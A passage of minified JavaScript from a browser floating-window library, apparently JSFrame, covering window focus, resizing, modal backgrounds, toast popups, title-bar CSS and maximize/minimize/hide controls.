t._hasFocus=!0,t._hasFocus=Date.now(),t.overrayTransparentScreenEnabled&&(t.transparence.style.width="0px",t.transparence.style.height="0px"),t.titleBar.style.backgroundColor=t.titleBarColorFocused,t.titleBar.style.color=t.titleBarCaptionColorFocused,t.frameBorderColorFocused&&(t.htmlElement.style.borderColor=t.frameBorderColorFocused),t.frameBorderWidthFocused&&(t.htmlElement.style.borderWidth=t.frameBorderWidthFocused,t.adjustFrameBorderRadius()),t.titleBarBorderBottomFocused&&(t.titleBar.style.borderBottom=t.titleBarBorderBottomFocused),t.frameComponentMap){t.frameComponentMap[r].handleTakingFocus()}return t.titleBar.className=t.titleBarClassNameFocused,t},F.prototype.show=function(e){return this.htmlElement.style.display="flex",e&&0==e.requestFocus||this.requestFocus(),this},F.prototype.showModal=function(e){var t=this,r=new i;r.showTitleBar=!0,r.showCloseButton=!1,r.frameBorderRadius="0px",r.frameBorderStyle="none",r.frameBorderWidthDefault="0px",r.frameBorderWidthFocused="0px",r.frameBoxShadow=null,r.frameBackgroundColor="transparent",r.frameComponents=[],r.frameHeightAdjust=0,r.titleBarHeight="0px",r.titleBarBorderBottomFocused=null,r.titleBarCaptionLeftMargin="0px",r.onInitialize=function(){},r.pullUpDisabled=!0;var o=t.parentCanvas,n=x.CFRAME.MODAL_BACKGROUND_FRAME_ID_PREFIX+t.id,a=new c(n,0,0,1,1,r);a.setSize(window.innerWidth,window.innerHeight,!0),a.setResizable(!1),window.addEventListener("resize",function(){a.setSize(window.innerWidth,window.innerHeight,!0)}),t.modalBackgroundWindowId=n,a.hide(),o.addWindow(a),a.setTitle("").getFrameView().innerHTML='<div class="jsframe-modal-window-background"></div>',a.getFrameView().style.backgroundColor="rgba(0,0,0,0.0)",a.show(),t.show(),e&&t.setOnCloseFrameListener(e)},c.prototype.hide=function(){return this.htmlElement.style.display="none",this},c.prototype.onmouseDown=function(e){document.body.ondrag=function(){return!1},this.decorator=F.prototype.onmouseDown,this.decorator(e);var t=this.parent,r=this.parentCanvas;for(var o in r.beanList){var n=r.beanList[o];o==t.getWindowId()||n.handleReleasingFocus()}t.handleTakingFocus()},c.prototype.mouseUp=function(e){var t=this;(t.overrayTransparentScreenEnabled||t.overrayTransparentScreenOnResize)&&(t.parentCanvas.onTopObject==t?(t.transparence.style.width="0px",t.transparence.style.height="0px"):t.overrayTransparentScreenEnabled&&(t.transparence.style.width=parseInt(t.iframe.width)+"px",t.transparence.style.height=parseInt(t.iframe.height)+"px")),t.decorator=F.prototype.mouseUp,t.decorator(e),document.body.ondrag=null,document.body.onselectstart=null,t.transparence.style.pointerEvents="none"},c.prototype.setMinFrameSize=function(e,t){this.minFrameWidth=e,this.minWindowHeight=t},c.prototype.resize=function(e,t,r,o,n){var a=this;if(!a.resizable&&n)return null;var i=parseInt(a.htmlElement.style.left,10),l=parseInt(a.htmlElement.style.top,10),s=parseInt(a.htmlElement.style.width,10),d=parseInt(a.htmlElement.style.height,10);n&&s+r<a.minFrameWidth&r<0&&(a.htmlElement.style.width=s+"px",r=0),n&&d+o<a.minWindowHeight&o<0&&(a.htmlElement.style.height=d+"px",o=0),a.htmlElement.style.left=i+e+"px",a.htmlElement.style.top=l+t+"px",a.htmlElement.style.width=s+r+"px",a.htmlElement.style.height=d+o+"px";var u=parseInt(a.canvas.canvasElement.style.width,10),p=parseInt(a.canvas.canvasElement.style.height,10);for(var m in a.canvas.canvasElement.style.width=u+r+"px",a.canvas.canvasElement.style.height=p+o+"px",a.titleBar.style.width=u-a.ifDelta+r+0+"px",a.iframe.width=u-a.ifDelta+r+0+"px",a.iframe.height=p-a.ifDelta+o+a.frameHeightAdjust+"px",(a.overrayTransparentScreenEnabled||a.overrayTransparentScreenOnResize)&&(a.transparence.style.width=parseInt(a.iframe.width)+"px",a.transparence.style.height=parseInt(a.iframe.height)+"px"),a.frameComponentMap){a.frameComponentMap[m].updateAlign()}for(var c in a.canvas.beanList){var h=a.canvas.beanList[c];"cmarkerwindow"==h.htmlElement.typeName&&("RD"==h.htmlElement.usage?(h.htmlElement.style.left=parseInt(h.htmlElement.style.left)+r+"px",h.htmlElement.style.top=parseInt(h.htmlElement.style.top)+o+"px"):"DD"==h.htmlElement.usage?(h.htmlElement.style.width=parseInt(h.htmlElement.style.width)+r+"px",h.htmlElement.style.top=parseInt(h.htmlElement.style.top)+o+"px"):"RR"==h.htmlElement.usage&&(h.htmlElement.style.left=parseInt(h.htmlElement.style.left)+r+"px",h.htmlElement.style.height=parseInt(h.htmlElement.style.height)+o+"px"))}},c.prototype.resizeDirect=function(e,t,r){var o=this;if(!o.resizable&&r)return null;o.htmlElement.style.width=e+"px",o.htmlElement.style.height=t+"px";parseInt(o.canvas.canvasElement.style.width),parseInt(o.canvas.canvasElement.style.height);for(var n in o.canvas.canvasElement.style.width=e+"px",o.canvas.canvasElement.style.height=t-o.titleBar.style.height+"px",o.titleBar.style.width=e-o.ifDelta+"px",o.iframe.width=e-o.ifDelta+"px",o.iframe.height=t-o.ifDelta+o.frameHeightAdjust+"px",(o.overrayTransparentScreenEnabled||o.overrayTransparentScreenOnResize)&&(o.transparence.style.width=parseInt(o.iframe.width)+"px",o.transparence.style.height=parseInt(o.iframe.height)+"px"),o.frameComponentMap){o.frameComponentMap[n].updateAlign()}for(var a in o.canvas.beanList){var i=o.canvas.beanList[a];"cmarkerwindow"==i.htmlElement.typeName&&("RD"==i.htmlElement.usage?(i.htmlElement.style.left=e+"px",i.htmlElement.style.top=t+"px"):"DD"==i.htmlElement.usage?(i.htmlElement.style.width=e+"px",i.htmlElement.style.top=t+"px"):"RR"==i.htmlElement.usage&&(i.htmlElement.style.left=e+"px",i.htmlElement.style.height=t+"px"))}},c.prototype.requestFocus=function(){var e=this.parentCanvas.beanList;for(var t in e){var r=e[t];t==this.getWindowId()?r.handleTakingFocus():r.handleReleasingFocus()}this.parentCanvas.pullUp(this.id)},c.prototype.setUrl=function(r){var n=this;return new Promise(function(e,t){r?n.setUseIframe(!0):(n.setUseIframe(!1),e()),n.iframe.src=r,n.iframe.onload=function(){n.iframe.contentWindow.document.onmousemove=function(e){var t=n.getLeft(),r=n.getTop(),o=document.createEvent("MouseEvents");o.initMouseEvent("mousemove",!0,!1,window,e.detail,e.screenX,e.screenY,e.pageX+t,e.pageY+r,e.ctrlKey,e.altKey,e.shiftKey,e.metaKey,e.button,null),n.parentCanvas.windowMouseMove(o),n.onMouseMoveOnIframe&&n.onMouseMoveOnIframe(o)},n.iframe.contentWindow.document.onmouseup=function(e){var t=n.getLeft(),r=n.getTop(),o=document.createEvent("MouseEvents");o.initMouseEvent("mouseup",!0,!1,window,e.detail,e.screenX,e.screenY,e.pageX+t,e.pageY+r,e.ctrlKey,e.altKey,e.shiftKey,e.metaKey,e.button,null),n.parentCanvas.windowMouseUp(o),n.onMouseUpOnIframe&&n.onMouseUpOnIframe(o)},e(n,n.iframe.contentWindow.document)}})},c.prototype.getIfDocument=function(){return this.iframe.contentWindow.document},c.prototype.setScrolling=function(e){this.iframe.scrolling=e},c.prototype.getScrolling=function(e){return this.iframe.scrolling},c.prototype.setResizable=function(e){return this.resizable=e,this.enableMarkers(e),this},c.prototype.setControl=function(e){e&&((e.frame=this).control=this.jsFrame.createWindowEventHelper(e),this.control.setupDefaultEvents(e))},l(d,w),d.prototype.getWindow=function(e){return this.beanList[e]},d.prototype.addWindow=function(e){var t=e.getWindowId(),r=e.getName();this.beanIdName[t]=r,this.beanNameId[r]=t,this.addBean(e)},d.prototype.containsWindowName=function(e){if(this.beanNameId[e])return!0},d.prototype.getWindowByName=function(e){var t=this.beanNameId[e];return t?this.getWindow(t):null},d.prototype.windowMouseMove=function(e){if(null==this.currentObject)return null;var t=!1,r=this.beanList;for(var o in r){var n=r[o],a=n.canvas.mouseMove(e);if(t|=null!=a,null!=a&&"cmarkerwindow"==a.targetTypeName){var i=a.targetObject;n.transparence.style.pointerEvents="auto","RD"==i.usage?n.resize(0,0,a.deltaX,a.deltaY,!0):"DD"==i.usage?n.resize(0,0,0,a.deltaY,!0):"RR"==i.usage&&n.resize(0,0,a.deltaX,0,!0)}}t||"childcanvas"==this.mouseDownSource||this.mouseMove(e)},d.prototype.windowMouseUp=function(e){this.mouseUp(e);var t=this.beanList;for(var r in t){t[r].mouseUp(e)}},d.prototype.removeBean=function(e){var t=this,r=t.beanList,o=r[e];if(null!=o){var n=o._hasFocus;t.canvasElement.removeChild(o.htmlElement),delete r[e];var a=t.beanIdName[e];a&&(delete t.beanIdName[e],delete t.beanNameId[a]);var i=0,l=null;if(n){for(var e in r){var s=r[e];i<=s._hasFocusTime&&!s.pullUpDisabled&&(i=s._hasFocusTime,l=s)}l&&l.requestFocus()}o.parentCanvas=null}},l(T,s),u.prototype.getDomPartsBuilder=function(){return this.domPartsBuilder||(this.domPartsBuilder=new m),this.domPartsBuilder},u.prototype.create=function(e){var t={};t.name=e.name;var r=e.title,o=e.left,n=e.top,a=e.width,i=e.height,l=e.appearance,s=e.appearanceName,d=e.appearanceParam,u=e.style,p=e.minWidth,m=e.minHeight,c=e.html,h=e.resizable,f=e.movable,y=e.url,b=e.urlLoaded;s&&(l=this.createPresetStyle(s,{appearanceParam:d}));var g=this.createFrame(o,n,a,i,l,t);if(r&&g.setTitle(r),c&&g.setHTML(c),y){var C=g.setUrl(y);b&&C.then(b)}if(0==h&&g.setResizable(!1),0==f&&g.setMovable(!1),p&&m&&(g.minFrameWidth=p),m&&(g.minWindowHeight=m),u){var v=g.getFrameView();for(var B in u)u.hasOwnProperty(B)&&(v.style[B]=u[B])}return g},u.prototype.createFrame=function(e,t,r,o,n,a){n||(n=this.createFrameAppearance()),n.initialize(),e||(e=0),t||(t=0),r||(r=128),o||(o=128);var i=new c("window_"+this.generateUUID(),e,t,r,o,n);if(i.jsFrame=this,a&&a.name&&i.setName(a.name),i.hide(),this.windowManager.addWindow(i),n.getTitleBarStyle){var l=n.getTitleBarStyle();l&&i.setTitleBarClassName(l.titleBarClassNameDefault,l.titleBarClassNameFocused)}return i},u.prototype.containsWindowName=function(e){return this.windowManager.containsWindowName(e)},u.prototype.getWindowByName=function(e){return this.windowManager.getWindowByName(e)},u.prototype.generateUUID=function(){var r=Date.now();return"xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx".replace(/[xy]/g,function(e){var t=(r+16*Math.random())%16|0;return r=Math.floor(r/16),("x"==e?t:3&t|8).toString(16)})},u.prototype.createFrameAppearance=function(){return new i},u.prototype.createAnimator=function(){return new n},u.prototype.createWindowEventHelper=function(e){return e||(e={}),e.verticalAlign=this.vAlign,e.horizontalAlign=this.hAlign,new o(e)},u.prototype.createPresetStyle=function(e,t){var r=this.createFrameAppearance();if(t&&t.focusedFrameOnly&&(r.focusedFrameOnly=t.focusedFrameOnly),a[e]){var o=a[e],n=null;return t&&t.appearanceParam&&(n=t.appearanceParam),o.getStyle(r,n)}return r},u.prototype.showToast=function(e){if(e){var t=this,r=60,o=260,n=1e3,a=window.innerHeight-10-r/2,i=window.innerHeight-20-r/2,l="",s=!1,d={borderRadius:"10px",background:"rgba(0,0,0,0.8)"};e.style&&(d=e.style),e.height&&(r=e.height),e.width&&(o=e.width),e.duration&&(n=e.duration),e.align&&("top"==e.align?(a=10+r/2,i=20+r/2):"center"==e.align&&(a=window.innerHeight/2,i=window.innerHeight/2)),e.html&&(l=e.html),e.text&&(l=e.text),s=1==e.closeButton;var u=t.createPresetStyle("toast");d.borderRadius&&(u.frameBorderRadius=d.borderRadius),e.closeButtonColor&&(u.captionClor=e.closeButtonColor);var p=t.create({name:"toast_"+t.generateUUID(),width:o,height:r,movable:!1,resizable:!1,appearance:u,style:d,html:'<div id="my_element" style="box-sizing:border-box;display: flex;justify-content: center;align-items: center;padding:10px;font-size:16px;color:darkgray;height:'+r+'px">'+l+"</div>"});s||p.hideFrameComponent("closeButton");var m=window.innerWidth/2;"right"==t.hAlign&&(m=-m),"bottom"==t.vAlign&&(a-=window.innerHeight,i-=window.innerHeight),t.createAnimator().set(p).setDuration(300).fromPosition(m,a,"CENTER_CENTER").toPosition(m,i,"CENTER_CENTER").toAlpha(1).fromAlpha(0).start(0,!1).then(function(e){return e.setDuration(300).fromPosition(m,i,"CENTER_CENTER").toPosition(m,a,"CENTER_CENTER").fromAlpha(1).toAlpha(.5).start(n,!1)}).then(function(e){e.get().closeFrame()})}},p.prototype.setFocusCallback=function(e,t){this._focusTakingCallabck=e,this._focusReleasingCallabck=t},p.prototype.setFrame=function(e){this.frame=e,this.htmlElement.parentObject=e,this.updateAlign()},p.prototype.updateAlign=function(){var e=this,t=e.frameComponentAlign,r=e.frame,o=e.htmlElement.style;o.userSelect="none";var n=e.x,a=e.y,i=r.getWidth(),l=r.getHeight(),s=o.width,d=o.height;E.LEFT_TOP==t?(o.left=n+"px",o.top=a+"px"):E.HCENTER_TOP==t?(o.left=parseInt(i)/2-parseInt(s)/2+n+"px",o.top=a+"px"):E.RIGHT_TOP==t?(o.left=parseInt(i)-parseInt(s)+n+"px",o.top=a+"px"):E.LEFT_VCENTER==t?(o.left=n+"px",o.top=parseInt(l)/2-parseInt(d)/2+a+"px"):E.HCENTER_VCENTER==t?(o.left=parseInt(i)/2-parseInt(s)/2+n+"px",o.top=parseInt(l)/2-parseInt(d)/2+a+"px"):E.RIGHT_VCENTER==t?(o.left=parseInt(i)-parseInt(s)+n+"px",o.top=parseInt(l)/2-parseInt(d)/2+a+"px"):E.LEFT_BOTTOM==t?(o.left=n+"px",o.top=parseInt(l)-parseInt(d)+a+"px"):E.HCENTER_BOTTOM==t?(o.left=parseInt(i)/2-parseInt(s)/2+n+"px",o.top=parseInt(l)-parseInt(d)+a+"px"):E.RIGHT_BOTTOM==t&&(o.left=parseInt(i)-parseInt(s)+n+"px",o.top=parseInt(l)-parseInt(d)+a+"px")},p.prototype.handleTakingFocus=function(){this._focusTakingCallabck&&this._focusTakingCallabck()},p.prototype.handleReleasingFocus=function(){this._focusReleasingCallabck&&this._focusReleasingCallabck()},m.prototype.buildTextButtonAppearance=function(){return new h},m.prototype.buildButton=function(e){return this.buildTextButton(e)},m.prototype.buildTextButton=function(e){var t=e.size,r=t,o=t;null!=e.width&&(r=e.width),null!=e.height&&(o=e.height);var n=document.createElement("div"),a=e.borderWidth,i=e.borderRadius,l=e.borderColorDefault,s=e.borderColorFocused,d=e.borderColorHovered,u=e.borderColorPressed,p=e.borderStyleDefault,m=e.borderStyleFocused,c=e.borderStyleHovered,h=e.borderStylePressed,f=e.backgroundColorDefault,y=e.backgroundColorFocused,b=e.backgroundColorHovered,g=e.backgroundColorPressed,C=e.backgroundBoxShadow,v=e.fa,B=e.caption,E=e.imageDefault,x=e.imageFocused,w=e.imageHovered,F=e.imagePressed;E&&(E.style.pointerEvents="none"),x&&(x.style.pointerEvents="none"),w&&(w.style.pointerEvents="none"),F&&(F.style.pointerEvents="none");var T=e.captionColorDefault,A=e.captionColorFocused,D=e.captionColorHovered,I=e.captionColorPressed,S=e.captionShiftYpx,k=e.captionFontRatio;n._hasFrameFocus=!1,n._isMouseDown=!1,n.style.position="absolute",n.style.top="0px",n.style.left="0px",n.style.width=r+"px",n.style.height=o+"px",n.style.cursor="pointer",n.style.margin="0px",n.style.padding="0px",n.style.boxSizing="content-box",n.style.fontFamily="sans-serif",n.onmousedown=function(e){n._isMouseDown=!0,n._handleFocusDrawing("onmousedown")},n.onmouseout=function(e){n._isMouseDown=!1,n._handleFocusDrawing("onmouseout")},n.onmouseover=function(e){n._handleHoverDrawing()},n.onmouseup=function(e){n._isMouseDown=!1,n._handleFocusDrawing("onmouseup")},n._onTakeFocus=function(){n._hasFrameFocus=!0,n._handleFocusDrawing("_onTakeFocus")},n._onReleaseFocus=function(){n._hasFrameFocus=!1,n._handleFocusDrawing("_onReleaseFocus")},n._handleFocusDrawing=function(e){n._hasFrameFocus?n._isMouseDown?(n.style.borderColor=u,n.style.borderStyle=h,n.style.backgroundColor=g,n.style.color=I,F&&(n.innerHTML="",n.appendChild(F))):(n.style.borderColor=s,n.style.borderStyle=m,n.style.backgroundColor=y,n.style.color=A,x&&(n.innerHTML="",n.appendChild(x))):n._isMouseDown?(n.style.borderColor=u,n.style.borderStyle=h,n.style.backgroundColor=g,n.style.color=I,F&&(n.innerHTML="",n.appendChild(F))):(n.style.borderColor=l,n.style.borderStyle=p,n.style.backgroundColor=f,n.style.color=T,E&&(n.innerHTML="",n.appendChild(E)))},n._handleHoverDrawing=function(){n._hasFrameFocus,d&&(n.style.borderColor=d),c&&(n.style.borderStyle=c),b&&(n.style.backgroundColor=b),D&&(n.style.color=D),w&&(n.innerHTML="",n.appendChild(w))},n.style.textAlign="center",n.style.fontSize=o*k+"px",n.style.lineHeight=o+"px",n.style.borderWidth="1px",null!=a&&(n.style.borderWidth=a+"px"),null!=C&&(n.style.boxShadow=C),n.style.borderRadius=i+parseInt(n.style.borderWidth)+"px";if(E)n.innerHTML="",n.appendChild(E);else if(B){(_=document.createElement("span")).style.width="100%",_.style.marginTop=S+"px",_.style.display="inline-block",_.style.textAlign="center",_.style.fontFamily="sans-serif",_.appendChild(document.createTextNode(B)),n.appendChild(_)}else if(v){var _;(_=document.createElement("span")).style.width="100%",_.style.marginTop=S+"px",_.style.display="inline-block",_.style.textAlign="center",_.style.fontFamily="sans-serif",_.innerHTML='<i class="'+v+'"></i>',n.appendChild(_)}else 0;return n._handleFocusDrawing(),n},Object.freeze(x)},function(e,t,r){var o=r(6);"string"==typeof o&&(o=[[e.i,o,""]]);var n={hmr:!0,transform:void 0,insertInto:void 0};r(1)(o,n);o.locals&&(e.exports=o.locals)},function(e,t,r){(e.exports=r(0)(!1)).push([e.i,".jsframe-titlebar-default {\r\n    background: -webkit-gradient(linear, left top, left bottom, color-stop(0.0, #f5f5f5, color-stop(1.0, #f8f7f2)));\r\n    background: -webkit-linear-gradient(top, #f5f5f5, #f8f7f2);\r\n    background: -moz-linear-gradient(top, #f5f5f5, #f8f7f2);\r\n    background: linear-gradient(top, #f5f5f5, #f8f7f2);\r\n    border-top-left-radius: 6px;\r\n    border-top-right-radius: 6px;\r\n}\r\n\r\n.jsframe-titlebar-focused {\r\n    /* (c)2015 Johannes Jakob\r\n       Made with <3 in Germany */\r\n    background: -webkit-gradient(linear, left top, left bottom, color-stop(0.0, #ebebeb, color-stop(1.0, #d5d5d5)));\r\n    background: -webkit-linear-gradient(top, #ebebeb, #d5d5d5);\r\n    background: -moz-linear-gradient(top, #ebebeb, #d5d5d5);\r\n    background: linear-gradient(top, #ebebeb, #d5d5d5);\r\n    border-top-left-radius: 6px;\r\n    border-top-right-radius: 6px;\r\n}\r\n\r\n.jsframe-modal-window-background {\r\n    background: rgba(0, 0, 0, 0.6);\r\n    height: 100%;\r\n    widdth: 100%\r\n}",""])},function(e,t){e.exports=function(e){var t="undefined"!=typeof window&&window.location;if(!t)throw new Error("fixUrls requires window.location");if(!e||"string"!=typeof e)return e;var n=t.protocol+"//"+t.host,a=n+t.pathname.replace(/\/[^\/]*$/,"/");return e.replace(/url\s*\(((?:[^)(]|\((?:[^)(]+|\([^)(]*\))*\))*)\)/gi,function(e,t){var r,o=t.trim().replace(/^"(.*)"$/,function(e,t){return t}).replace(/^'(.*)'$/,function(e,t){return t});return/^(#|data:|http:\/\/|https:\/\/|file:\/\/\/|\s*$)/i.test(o)?e:(r=0===o.indexOf("//")?o:0===o.indexOf("/")?n+o:a+o.replace(/^\.\//,""),"url("+JSON.stringify(r)+")")})}},function(e,t,r){"use strict";var n=r(2),p=r(3);function o(e){this.windowMode="default",this.styleDisplay="flex",this.horizontalAlign="left",this.verticalAlign="top",this.keyListener=null,this.minimizeButton=null,this.maximizeButton=null,this.demaximizeButton=null,this.deminimizeButton=null,e.styleDisplay&&(this.styleDisplay=e.styleDisplay),e.minimizeButton&&(this.minimizeButton=e.minimizeButton),e.deminimizeButton&&(this.deminimizeButton=e.deminimizeButton),e.maximizeButton&&(this.maximizeButton=e.maximizeButton),e.demaximizeButton&&(this.demaximizeButton=e.demaximizeButton),e.hideButton&&(this.hideButton=e.hideButton),e.horizontalAlign&&(this.horizontalAlign=e.horizontalAlign),e.verticalAlign&&(this.verticalAlign=e.verticalAlign),this.animationEnabled=!1,this.animationDuration=100,this.frame=e.frame,this.hideFrameBorder=!0,this.hideTitleBar=!0,this.restoreKey=null,this.restoreDuration=null,this.restoreCallback=null,this.statsStore={},e.animation&&(this.animationEnabled=e.animation),e.animationDuration&&(this.animationDuration=e.animationDuration),this.resizeListener=this.handleOnResize.bind(this),this.eventListeners={}}o.prototype.on=function(e,t){this.eventListeners[e]=t},o.prototype.doMaximize=function(e){var t=this,r=t.frame;window.addEventListener("resize",t.resizeListener),t.saveCurrentWindowStats("maximize_mode"),t.hideTitleBar=!!e&&e.hideTitleBar,t.hideTitleBar?r.hideAllVisibleFrameComponents():(t.maximizeButton&&r.hideFrameComponent(t.maximizeButton),t.demaximizeButton&&r.showFrameComponent(t.demaximizeButton,t.styleDisplay)),r.setMovable(!1),r.setResizable(!1),e&&e.restoreKey&&(t.restoreKey=e.restoreKey),e&&e.restoreDuration&&(t.restoreDuration=e.restoreDuration),e&&e.restoreCallback&&(t.restoreCallback=e.restoreCallback),t.renderMaximizedMode({animation:t.animationEnabled,callback:e&&e.callback?e.callback:null,duration:e&&e.duration?e.duration:null})},o.prototype.renderMaximizedMode=function(e){var t=this,r=t.frame,o=t.loadWindowStats("maximize_mode"),n=0,a=0,i=0,l=0;t.hideTitleBar&&(n=0,a=-o.titleBarHeight),l=t.hideFrameBorder?(i=window.innerWidth,window.innerHeight+(t.hideTitleBar?o.titleBarHeight:0)):(i=window.innerWidth-2*o.frameBorderWidthDefault,window.innerHeight-2*o.frameBorderWidthDefault+(t.hideTitleBar?o.titleBarHeight:0)),"right"==t.horizontalAlign&&(n=-i),"bottom"==t.verticalAlign&&(a=-l);var s=function(){r.setPosition(n,a),t.hideFrameBorder&&(r.frameBorderWidthDefault=0,r.frameBorderWidthFocused=0,r.htmlElement.style.borderWidth="0px"),r.setSize(i,l,!0),t.hideTitleBar&&(t.restoreKey&&(t.keyListener=function(e){e.key===t.restoreKey&&t.doDemaximize({duration:t.restoreDuration?t.restoreDuration:null,callback:t.restoreCallback?t.restoreCallback:null})}),window.addEventListener("keydown",t.keyListener),r.iframe&&r.iframe.contentWindow.addEventListener("keydown",t.keyListener)),t.windowMode="maximized",e&&e.callback&&e.callback(t.frame,{eventType:"maximized"}),t.eventListeners.maximized&&t.eventListeners.maximized(t.frame,{eventType:"maximized"})};e&&e.animation?t.animateFrame({frame:r,from:o,to:{left:n,top:a,width:i,height:l},duration:e.duration?e.duration:t.animationDuration,callback:s}):s()},o.prototype.doDemaximize=function(e){var t=this,r=t.frame;t.hasWindowStats("maximize_mode")&&(t.hideTitleBar||(t.maximizeButton&&r.showFrameComponent(t.maximizeButton,t.styleDisplay),t.demaximizeButton&&r.hideFrameComponent(t.demaximizeButton)),t.restoreWindow({restorePosition:!0,restoreMode:"maximize_mode",animation:t.animationEnabled,callback:e&&e.callback?e.callback:null,forceShowFrameComponents:t.animationEnabled&&t.hideTitleBar,duration:e&&e.duration?e.duration:null,eventType:"demaximized"}))},o.prototype.handleOnResize=function(){this.renderMaximizedMode()},o.prototype.doMinimize=function(e){var t=this.frame;this.saveCurrentWindowStats("minimize_mode"),t.setResizable(!1),this.renderMinimizedMode({animation:this.animationEnabled,callback:e&&e.callback?e.callback:null,duration:e&&e.duration?e.duration:null})},o.prototype.renderMinimizedMode=function(e){var t=this,r=t.frame,o=t.loadWindowStats("minimize_mode"),n=t.getCurrentWindowStats(),a=t.getCurrentWindowStats();a.height=o.titleBarHeight;var i=function(){r.setSize(a.width,a.height,!0),t.windowMode="minimized",t.minimizeButton&&r.hideFrameComponent(t.minimizeButton),t.deminimizeButton&&r.showFrameComponent(t.deminimizeButton,t.styleDisplay),e.callback&&e.callback(t.frame,{eventType:"minimized"}),t.eventListeners.minimized&&t.eventListeners.minimized(t.frame,{eventType:"minimized"})};e&&e.animation?t.animateFrame({toAlpha:1,duration:e.duration?e.duration:t.animationDuration,frame:r,from:n,to:a,callback:i}):i()},o.prototype.doDeminimize=function(e){var t=this,r=t.frame;t.hasWindowStats("minimize_mode")&&(t.minimizeButton&&r.showFrameComponent(t.minimizeButton,t.styleDisplay),t.deminimizeButton&&r.hideFrameComponent(t.deminimizeButton),t.restoreWindow({restorePosition:!1,restoreMode:"minimize_mode",animation:t.animationEnabled,duration:e&&e.duration?e.duration:null,callback:e&&e.callback?e.callback:null,eventType:"deminimized"}))},o.prototype.doHide=function(e){var t=this.frame;this.saveCurrentWindowStats("hide_mode"),t.setResizable(!1),this.renderHideMode({silent:e.silent,animation:this.animationEnabled,duration:e&&e.duration?e.duration:null,callback:e&&e.callback?e.callback:null,align:e&&e.align?e.align:null,offset:e.offset})},o.prototype.renderHideMode=function(e){var t=this,r=t.frame,o=t.loadWindowStats("hide_mode"),n=t.getCurrentWindowStats(),a={x:0,y:0};e.offset&&(a=e.offset);var i=0,l=0,s=e&&e.align?e.align:"LEFT_TOP";s&&p.LEFT_TOP!=s?p.HCENTER_TOP==s?(i=n.left+n.width/2,l=n.top):p.RIGHT_TOP==s?(i=n.left+n.width,l=n.top):p.LEFT_VCENTER==s?(i=n.left,l=n.top+n.height/2):p.HCENTER_VCENTER==s?(i=n.left+n.width/2,l=n.top+n.height/2):p.RIGHT_VCENTER==s?(i=n.left+n.width,l=n.top+n.height/2):p.LEFT_BOTTOM==s?(i=n.left,l=n.top+n.height):p.HCENTER_BOTTOM==s?(i=n.left+n.width/2,l=n.top+n.height):p.RIGHT_BOTTOM==s?(i=n.left+n.width,l=n.top+n.height):"ABSOLUTE"==s&&(i=a.x,l=a.y):(i=n.left,l=n.top);var d={left:i,top:l,width:0,height:o.titleBarHeight},u=function(){r.setSize(d.width,d.height,!0),t.windowMode="hid",e&&e.callback&&e.callback(t.frame,{eventType:"hid"}),t.eventListeners.hid&&t.eventListeners.hid(t.frame,{eventType:"hid"})};r.hideAllVisibleFrameComponents(),e&&e.animation?t.animateFrame({fromAlpha:e.silent?0:1,toAlpha:0,duration:e.duration?e.duration:t.animationDuration,frame:r,from:n,to:d,callback:u}):u()},o.prototype.doDehide=function(e){this.frame;this.hasWindowStats("hide_mode")&&this.restoreWindow({duration:e&&e.duration?e.duration:null,restorePosition:!0,restoreMode:"hide_mode",animation:this.animationEnabled,forceShowFrameComponents:!0,callback:e&&e.callback?e.callback:null,eventType:"dehided"})},o.prototype.loadWindowStats=function(e){return this.statsStore[e]},o.prototype.saveCurrentWindowStats=function(e){this.statsStore[e]=this.getCurrentWindowStats()},o.prototype.clearWindowStats=function(e){this.statsStore[e]=null},o.prototype.hasWindowStats=function(e){return this.statsStore[e]},o.prototype.getCurrentWindowStats=function(){var e=this.frame,t=parseInt(e.titleBar.style.height,10),r=e.frameBorderWidthDefault,o=e.frameBorderWidthFocused;return{left:e.getLeft(),top:e.getTop(),width:e.getWidth(),height:e.getHeight(),titleBarHeight:t,frameBorderWidthDefault:r,frameBorderWidthFocused:o,resizable:e.resizable,movable:e.movable}},o.prototype.restoreWindow=function(t){var r=this,o=r.frame,n=r.loadWindowStats(t.restoreMode),a=r.getCurrentWindowStats();o.frameBorderWidthDefault=n.frameBorderWidthDefault,o.frameBorderWidthFocused=n.frameBorderWidthFocused,o.htmlElement.style.borderWidth=o.frameBorderWidthFocused;var e=function(){t&&0==t.restorePosition&&(n.left=a.left,n.top=a.top),o.setPosition(n.left,n.top);o.setSize(n.width,n.height,!0),o.setResizable(n.resizable),o.setMovable(n.movable),r.clearWindowStats(t.restoreMode),r.keyListener&&(window.removeEventListener("keydown",r.keyListener),o.iframe&&o.iframe.contentWindow.removeEventListener("keydown",r.keyListener),r.keyListener=null),r.windowMode="default",t&&t.forceShowFrameComponents&&o.showAllVisibleFrameComponents(),o.show();var e="restored";t&&t.eventType&&(e=t.eventType),t&&t.callback&&t.callback(r.frame,{eventType:e}),r.eventListeners[e]&&r.eventListeners[e](r.frame,{eventType:e})};t&&t.animation?r.animateFrame({duration:t.duration?t.duration:r.animationDuration,frame:o,from:a,to:n,callback:e}):e(),window.removeEventListener("resize",r.resizeListener)},o.prototype.animateFrame=function(t){var e=isNaN(t.fromAlpha)?1:t.fromAlpha,r=t.from,o=t.to;(new n).set(t.frame).setDuration(t.duration?t.duration:this.animationDuration).fromPosition(r.left,r.top,"LEFT_TOP").toPosition(o.left,o.top,"LEFT_TOP").fromWidth(r.width).fromHeight(r.height).toWidth(o.width).toHeight(o.height).fromAlpha(e).toAlpha(0==t.toAlpha?0:1).start(0,!1).then(function(e){t.callback()})},o.prototype.setupDefaultEvents=function(r){var e=this;e.maximizeButton&&e.frame.on(e.maximizeButton,"click",function(e,t){e.control.doMaximize({hideTitleBar:!0===r.maximizeWithoutTitleBar,duration:100,restoreKey:r.restoreKey?r.restoreKey:"Escape",restoreDuration:100,callback:function(e,t){},restoreCallback:function(e,t){jsFrame.showToast({text:e.getName()+" "+t.eventType})}})}),e.demaximizeButton&&e.frame.on(e.demaximizeButton,"click",function(e,t){e.control.doDemaximize({})}),e.minimizeButton&&e.frame.on(e.minimizeButton,"click",function(e,t){e.control.doMinimize({})}),e.deminimizeButton&&e.frame.on(e.deminimizeButton,"click",function(e,t){e.control.doDeminimize({})}),e.hideButton&&e.frame.on(e.hideButton,"click",function(e,t){e.control.doHide({align:"CENTER_BOTTOM"})})},e.exports=o},function(e,t){var r=function(){function e(){var 